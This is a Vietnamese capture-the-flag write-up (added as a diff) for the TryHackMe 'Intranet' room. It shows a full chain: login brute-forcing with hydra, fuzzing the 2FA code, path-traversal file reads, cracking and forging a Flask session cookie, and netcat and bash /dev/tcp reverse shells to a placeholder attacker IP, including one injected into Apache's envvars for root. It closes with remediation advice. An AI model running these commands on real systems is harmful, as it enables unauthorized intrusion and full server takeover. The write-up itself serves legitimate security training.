@@ -1,0 +1,348 @@
+---
+title: 'Intranet: From Brute-Forced Login to Root via Flask Secret Cracking and Apache envvars Hijack'
+description: 'Hướng dẫn giải phòng Intranet trên TryHackMe — brute-force đăng nhập Flask, vượt 2FA, khai thác LFI để lộ mã nguồn, crack Flask secret key, giả mạo JWT, pivot qua Apache đến user khác, và chiếm quyền root qua envvars.'
+date: 2026-11-15
+platform: tryhackme
+room: 'Intranet'
+roomUrl: 'https://tryhackme.com/room/securesolacodersintra'
+difficulty: medium
+tags:
+  - 'web'
+  - 'lfi'
+  - 'jwt'
+  - 'privesc'
+  - 'linux'
+  - 'rce'
+  - 'password-cracking'
+  - 'brute-force'
+  - 'flask'
+  - 'ssh'
+vulnClasses:
+  - 'weak credentials'
+  - 'authentication bypass'
+  - 'local file inclusion'
+  - 'insecure sudo configuration'
+  - 'flask secret key cracking'
+  - 'insecure 2fa implementation'
+  - 'jwt token forgery'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng "Intranet" trên TryHackMe. Một máy Linux với sáu dịch vụ ẩn giấu một ứng dụng Flask intranet sau những thông tin đăng nhập yếu và mã 2FA chỉ 4 chữ số. Lỗ hổng local file inclusion lộ mã nguồn, tiết lộ session key dễ đoán. Chúng ta crack nó, giả mạo JWT admin, kích hoạt_ _`os.system()`_ _để RCE, pivot sang user khác qua Apache, và chiếm quyền root bằng cách hi-jack_ _`/etc/apache2/envvars`\*\*. Bảy flag, bảy bài học._
+
+> Các flag, thông tin đăng nhập và session secret đều đã được ẩn. Intranet là một thử thách huấn luyện hợp pháp trên TryHackMe; mọi thứ ở đây được thực hiện trên mục tiêu luyện tập được cấp phép. Các giá trị hiển thị dạng `<redacted>` là thật trên máy nhưng đã bị ẩn ở đây.
+
+### Tóm tắt — toàn bộ chuỗi tấn công
+
+<Callout type="tldr">
+
+Brute-force `anders@securesolacoders.no` trên trang đăng nhập Flask (port 8080) → vượt 2FA 4 chữ số bằng cách fuzz toàn bộ 10 000 mã → khai thác **LFI** trong endpoint cập nhật tin tức để đọc `/etc/passwd`, rồi `/proc/self/stat` → `/proc/<pid>/cmdline` để xác định ứng dụng tại `/home/devops/app.py` → mã nguồn tiết lộ **Flask secret key** là `secret_key_` + số ngẫu nhiên 6 chữ số → crack bằng `flask-unsign` → **giả mạo JWT admin** → trường `debug` ẩn trong admin panel gọi `os.system()` → **RCE với quyền devops** → Apache trên port 80 chạy với quyền `anders` và `/var/www/html` ghi được → upload PHP reverse shell → **chuyển ngang sang anders** → `sudo` cho phép anders restart `apache2`, và `/etc/apache2/envvars` ghi được → inject reverse shell vào envvars → `sudo service apache2 restart` → **root**.
+
+Bảy flag xuyên suốt các tầng web, crypto và hệ thống, một chuỗi liên tục.
+
+</Callout>
+
+**Chuỗi tấn công:** Brute-force login → Vượt 2FA → LFI → Lộ mã nguồn → Crack Flask key → Giả mạo JWT → RCE (devops) → Chuyển ngang (anders) → Hi-jack Apache envvars → Root.
+
+### Mục tiêu
+
+```bash
+export IP=<target-ip>
+```
+
+Một máy Linux (Ubuntu) với sáu port mở chạy nhiều dịch vụ:
+
+```javascript
+Port 7     echo
+Port 21    vsftpd 3.0.5
+Port 22    OpenSSH 8.2p1
+Port 23    tcpwrapped
+Port 80    Apache httpd 2.4.41
+Port 8080  Werkzeug 2.2.2 (Python 3.8.10) → Flask intranet app
+```
+
+Port 8080 chuyển hướng ngay đến `/login` — một ứng dụng intranet doanh nghiệp xây trên Flask. Port 80 chạy trang Apache tĩnh. Cuộc tấn công bắt đầu từ form đăng nhập Flask.
+
+### Bức tranh lỗ hổng
+
+<Callout type="insight">
+
+Phòng này xâu chuỗi **bảy điểm yếu riêng biệt** xuyên ba tầng:
+
+1. **Thông tin đăng nhập yếu** — mật khẩu theo mẫu tên công ty + năm, dễ dàng crack với wordlist tùy chỉnh nhỏ.
+2. **2FA không an toàn** — mã số 4 chữ số không giới hạn số lần thử hoặc khóa tài khoản, brute-force trong vài giây.
+3. **Local file inclusion** — endpoint cập nhật tin tức truyền đầu vào người dùng trực tiếp vào `open()` mà không kiểm tra đường dẫn.
+4. **Flask secret key dễ đoán** — `secret_key_` + `random.randrange(100000, 999999)` chỉ có 900 000 khả năng.
+5. **RCE qua form ẩn** — admin panel gọi `os.system()` trên tham số POST.
+6. **Apache chạy với quyền user thường** — chuyển ngang qua webroot ghi được.
+7. **envvars ghi được + sudo restart** — kỹ thuật leo thang đặc quyền kinh điển qua Apache envvars.
+
+Mỗi điểm yếu đơn lẻ đã là một phát hiện; xâu chuỗi lại với nhau, chúng đưa từ vô danh đến root.
+
+</Callout>
+
+### Bước 1 — Brute-force trang đăng nhập Flask
+
+Form đăng nhập trên port 8080 chấp nhận username dạng email. Kiểm tra cho thấy ba tài khoản hợp lệ — `admin@securesolacoders.no`, `anders@securesolacoders.no`, và `devops@securesolacoders.no` — tất cả đều trả về "invalid password" thay vì "user not found" (lỗ hổng liệt kê username).
+
+Tạo wordlist cơ sở từ tên công ty và các mẫu phổ biến, sau đó mở rộng với John rules:
+
+```bash
+cat > base.txt << 'EOF'
+anders
+devops
+securesolacoders
+ssc
+senior
+developer
+EOF
+
+cat > users.txt << 'EOF'
+admin@securesolacoders.no
+anders@securesolacoders.no
+devops@securesolacoders.no
+EOF
+```
+
+Định nghĩa John rule để thêm số và ký tự đặc biệt:
+
+```javascript
+[List.Rules:TryHackMe-Intranet]
+Az"[0-9]"
+Az"[0-9][0-9]"
+Az"[0-9][0-9][0-9]"
+Az"[0-9][0-9][0-9][0-9]"
+Az"[0-9]" $[!$§$%/()=?*@]
+```
+
+Tạo wordlist và khởi chạy tấn công:
+
+```bash
+john --wordlist=base.txt --rules=TryHackMe-Intranet --stdout > wordlist.txt
+# 78,610 candidates
+
+hydra -L users.txt -P wordlist.txt $IP -s 8080 \
+  http-post-form '/login:username=^USER^&password=^PASS^:Error'
+# [8080][http-post-form] host: $IP   login: anders@securesolacoders.no   password: <redacted>
+```
+
+Đăng nhập thành công → **Flag 1**.
+
+### Bước 2 — Vượt 2FA 4 chữ số
+
+Sau khi đăng nhập, ứng dụng yêu cầu mã xác thực SMS 4 chữ số. Kiểm tra HTML xác nhận trường chỉ chấp nhận đúng 4 ký tự. Không có giới hạn tốc độ, brute-force toàn bộ 10 000 khả năng:
+
+```bash
+seq -w 0 9999 > sms.txt
+
+wfuzz -w sms.txt -d "sms=FUZZ" \
+  -b "session=<redacted-session-cookie>" \
+  --hl 77 \
+  http://$IP:8080/sms
+# 000008312:   302   5 L   22 W   197 Ch   "8311"
+```
+
+Mã đúng kích hoạt chuyển hướng `302` thay vì phản hồi `200` chuẩn (77 dòng). Gửi mã → **Flag 2**.
+
+### Bước 3 — LFI để lộ mã nguồn Flask
+
+Bên trong intranet, nút "Update" cho tin tức gửi request với tham số file. Chặn bằng Burp tiết lộ một lỗ hổng **local file inclusion** kinh điển:
+
+```bash
+curl -b "session=<redacted-session-cookie>" \
+  "http://$IP:8080/update?file=../../../../etc/passwd"
+# root:x:0:0:root:/root:/bin/bash ...
+```
+
+Xác định vị trí process Flask:
+
+```bash
+# Lấy PID từ /proc/self/stat
+curl -b "session=<redacted-session-cookie>" \
+  "http://$IP:8080/update?file=../../../../proc/self/stat"
+# 669 (python3) ...
+
+# Lấy command line
+curl -b "session=<redacted-session-cookie>" \
+  "http://$IP:8080/update?file=../../../../proc/669/cmdline"
+# python3/home/devops/app.py
+```
+
+Đọc mã nguồn ứng dụng:
+
+```bash
+curl -b "session=<redacted-session-cookie>" \
+  "http://$IP:8080/update?file=../../../../home/devops/app.py"
+```
+
+Mã nguồn chứa **Flag 3** dưới dạng comment và tiết lộ logic tạo secret key.
+
+### Bước 4 — Crack Flask secret key và giả mạo JWT admin
+
+File `app.py` bị lộ cho thấy cách session signing key được tạo:
+
+```python
+key = "secret_key_" + str(random.randrange(100000, 999999))
+app.secret_key = str(key).encode()
+```
+
+<Callout type="insight">
+
+`random.randrange(100000, 999999)` chỉ tạo được 900 000 khả năng. Với tiền tố `secret_key_`, toàn bộ không gian khóa có thể brute-force một cách tầm thường. Đây không phải secret — nó chỉ là một rào cản tốc độ.
+
+</Callout>
+
+Tạo wordlist và crack bằng `flask-unsign`:
+
+```bash
+python3 -c "
+for i in range(100000, 999999):
+    print(f'secret_key_{i}')
+" > flask_wordlist.txt
+
+flask-unsign --unsign \
+  --wordlist flask_wordlist.txt \
+  --cookie '<redacted-session-cookie>'
+# secret_key_<redacted>
+```
+
+Giải mã token hiện tại và giả mạo token admin:
+
+```bash
+flask-unsign --decode --cookie '<redacted-session-cookie>'
+# {'logged_in': True, 'username': 'anders'}
+
+flask-unsign --sign \
+  --cookie "{'logged_in': True, 'username': 'admin'}" \
+  --secret 'secret_key_<redacted>'
+```
+
+Thay cookie session trong trình duyệt → truy cập `/admin` → **Flag 4**.
+
+### Bước 5 — RCE qua form debug của admin
+
+Kiểm tra mã nguồn trang admin tiết lộ một form HTML bị xóa dở. Mã nguồn `app.py` xác nhận tham số `debug` được truyền trực tiếp vào `os.system()`:
+
+```python
+@app.route("/admin", methods=["GET", "POST"])
+def admin():
+    if session.get("username") == "admin":
+        if request.method == "POST":
+            os.system(request.form["debug"])
+```
+
+Kích hoạt reverse shell:
+
+```bash
+# Thiết lập listener trên máy tấn công
+nc -lvnp 4445
+
+# Gửi payload với cookie admin giả mạo
+curl "http://$IP:8080/admin" -X POST \
+  -H "Cookie: session=<redacted-admin-cookie>" \
+  --data-urlencode "debug=rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc $ATTACKER_IP 4445 >/tmp/f"
+```
+
+Reverse shell với quyền `devops` → **Flag 5** trong `/home/devops/`.
+
+### Bước 6 — Chuyển ngang sang anders qua Apache
+
+Liệt kê bằng `ps aux` cho thấy Apache trên port 80 chạy với quyền user `anders`, không phải `www-data`. Webroot `/var/www/html` ghi được bởi tất cả:
+
+```bash
+ls -la /var/www/
+# drwxrwxrwx 2 root root ... html
+```
+
+Upload PHP reverse shell qua netcat:
+
+```bash
+# Trên máy nạn nhân (với quyền devops) — lắng nghe file
+nc -l -p 9001 > /var/www/html/revshell.php
+
+# Trên máy tấn công — gửi php-reverse-shell.php của pentestmonkey
+nc -w 3 $IP 9001 < php-reverse-shell.php
+
+# Thiết lập listener trên máy tấn công
+nc -lvnp 4446
+
+# Kích hoạt shell
+curl http://$IP/revshell.php
+```
+
+Reverse shell với quyền `anders` → **Flag 6** trong `/home/anders/`.
+
+### Bước 7 — Root qua hi-jack Apache envvars
+
+```bash
+sudo -l
+# (root) NOPASSWD: /usr/sbin/service apache2 *
+```
+
+<Callout type="insight">
+
+Khi Apache khởi động, nó source file `/etc/apache2/envvars` **với quyền root** để thiết lập các biến môi trường (`APACHE_RUN_USER`, `APACHE_RUN_GROUP`, v.v.). Nếu một user có thể **ghi vào envvars** và **restart Apache bằng sudo**, bất kỳ lệnh nào được inject vào envvars sẽ thực thi với quyền root.
+
+</Callout>
+
+File `/etc/apache2/envvars` ghi được bởi `anders`. Thêm SSH key để có shell ổn định, sau đó inject reverse shell:
+
+```bash
+# SSH vào với quyền anders để có shell đầy đủ
+ssh-keygen -t ed25519 -f intranet_key -N ''
+echo '<public-key>' >> /home/anders/.ssh/authorized_keys
+ssh -i intranet_key anders@$IP
+
+# Inject reverse shell vào envvars
+echo 'bash -i >& /dev/tcp/$ATTACKER_IP/4447 0>&1' >> /etc/apache2/envvars
+
+# Thiết lập listener trên máy tấn công
+nc -lvnp 4447
+
+# Restart Apache với sudo
+sudo /usr/sbin/service apache2 restart
+```
+
+Root shell → **Flag 7** trong `/root/`.
+
+### Tác động
+
+<Callout type="critical">
+
+**Cao — CVSS 3.1 8.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). Bắt đầu từ vị trí chưa xác thực:
+
+- **Brute-force thông tin đăng nhập** → đăng nhập hợp lệ mà không có khóa tài khoản hay giới hạn tốc độ.
+- **Vượt 2FA** → yếu tố thứ hai là mã 4 chữ số không giới hạn số lần thử, vô hiệu hóa hoàn toàn mục đích của nó.
+- **Đọc file tùy ý** → LFI lộ mã nguồn, secret và file hệ thống.
+- **RCE đầy đủ với hai user** → command injection qua `os.system()` và upload PHP shell.
+- **Chiếm quyền root** → envvars ghi được + sudo restart = leo thang đặc quyền dễ dàng.
+
+Chuỗi tấn công cho thấy các lớp kiểm soát yếu khuếch đại lẫn nhau như thế nào — không có bản vá đơn lẻ nào ngăn được toàn bộ chuỗi, nhưng bất kỳ bản vá nào cũng sẽ phá vỡ một mắt xích.
+
+</Callout>
+
+### Khuyến nghị khắc phục — phá vỡ mọi mắt xích
+
+<Callout type="fix">
+
+1. **Áp dụng khóa tài khoản và giới hạn tốc độ** cho form đăng nhập. Sau 5 lần thất bại, khóa tài khoản hoặc thêm độ trễ lũy thừa.
+2. **Giới hạn tốc độ và hết hạn mã 2FA.** Mã 4 chữ số chỉ chấp nhận được nếu giới hạn 3–5 lần thử trước khi vô hiệu. Dùng TOTP thay vì mã tĩnh.
+3. **Kiểm tra đường dẫn file trong endpoint cập nhật.** Phân giải bằng `os.path.realpath()` và từ chối mọi thứ ngoài thư mục cho phép. Không bao giờ truyền đầu vào trực tiếp vào `open()`.
+4. **Dùng secret key ngẫu nhiên mật mã học.** Thay `random.randrange()` bằng `os.urandom(32)`. 900 000 khả năng không phải secret.
+5. **Xóa lệnh gọi** **`os.system()`\*\***.\*\* Không có lý do hợp lệ để một web form thực thi lệnh shell tùy ý.
+6. **Chạy Apache với quyền** **`www-data`**, không phải user thường. Đặt quyền đúng cho `/var/www/html` (755, sở hữu bởi root).
+7. **Giới hạn quyền ghi** **`/etc/apache2/envvars`** chỉ cho root. Quy tắc sudo không nên tồn tại song song với file envvars ghi được.
+
+</Callout>
+
+### Bài học rút ra
+
+- **Liệt kê username là quân domino đầu tiên.** Thông báo lỗi khác nhau cho "sai user" và "sai mật khẩu" tặng cho kẻ tấn công danh sách username miễn phí.
+- **2FA không giới hạn tốc độ chỉ là hình thức.** Mã 4 chữ số không khóa được brute-force trong chưa đầy một phút — nó thêm độ trễ, không thêm bảo mật.
+- **LFI là công cụ tìm chìa khóa.** Khi đã đọc được file, mục tiêu đầu tiên luôn là mã nguồn ứng dụng — secret hardcode trong đó mở khóa giai đoạn tiếp theo.
+- **`random`** **không phải** **`secrets`\*\***.\*\* Module `random` của Python không an toàn về mặt mật mã. Cho mọi thứ liên quan bảo mật, dùng `secrets.token_hex()` hoặc `os.urandom()`.
+- **`os.system()`** **trong web app là RCE chờ sẵn.** Nếu bắt buộc phải chạy lệnh, dùng `subprocess.run()` với danh sách đối số cố định và không dùng shell.
+- **Apache envvars là vector leo thang đặc quyền đã biết.** envvars ghi được + sudo restart = root. Đã được ghi chép, đơn giản, và luôn hoạt động.
+
+Cảm ơn bạn đã đọc. Intranet là một cuộc chạy bảy flag cho thấy các lớp kiểm soát yếu sụp đổ như thế nào khi mỗi lớp rò rỉ vừa đủ cho exploit tiếp theo. Không có bug nào ở đây là kỳ lạ — bài học nằm ở chuỗi.
